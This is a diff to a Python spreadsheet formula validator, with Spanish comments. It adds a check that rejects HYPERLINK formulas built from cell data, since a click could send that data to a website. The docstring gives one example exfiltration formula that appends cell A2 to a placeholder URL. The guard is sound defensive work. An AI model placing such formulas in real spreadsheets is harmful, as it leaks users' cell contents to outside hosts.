@@ -94,6 +94,30 @@ def _sin_literales(f: str) -> str:
     return _RE_LITERAL.sub('""', f)
 
 
+def _hyperlink_con_datos(texto: str) -> bool:
+    """
+    HYPERLINK solo se admite con una dirección literal ("https://..."). Si el primer argumento
+    lleva referencias o concatenaciones (=HYPERLINK("http://x/?"&A2)) un clic enviaría el
+    contenido de la celda a esa web.
+    """
+    plano = _RE_LITERAL.sub('""', texto)
+    for m in re.finditer(r"(?<![\w.])HYPERLINK\s*\(", plano, re.IGNORECASE):
+        prof, arg = 0, []
+        for ch in plano[m.end():]:
+            if ch == "(":
+                prof += 1
+            elif ch == ")":
+                if prof == 0:
+                    break
+                prof -= 1
+            elif ch in ",;" and prof == 0:
+                break
+            arg.append(ch)
+        if "".join(arg).strip() != '""':
+            return True
+    return False
+
+
 def analizar_formula(texto: str) -> Tuple[bool, Optional[str]]:
     """
     Devuelve (es_formula_valida, motivo_si_se_rechaza).
@@ -116,6 +140,8 @@ def analizar_formula(texto: str) -> Tuple[bool, Optional[str]]:
     m = _RE_FUNC_PELIGROSA.search(f)
     if m:
         return False, t("función no permitida ({nombre}): ejecuta código o accede a la red", nombre=m.group(1).upper())
+    if _hyperlink_con_datos(texto):
+        return False, t("HYPERLINK con datos de celdas o texto compuesto: podría enviar su contenido a una web")
     if "|" in f or "\\" in f or "://" in f or _RE_LIBRO_EXTERNO.search(f):
         return False, t("referencia externa / DDE no permitida")
     return True, None
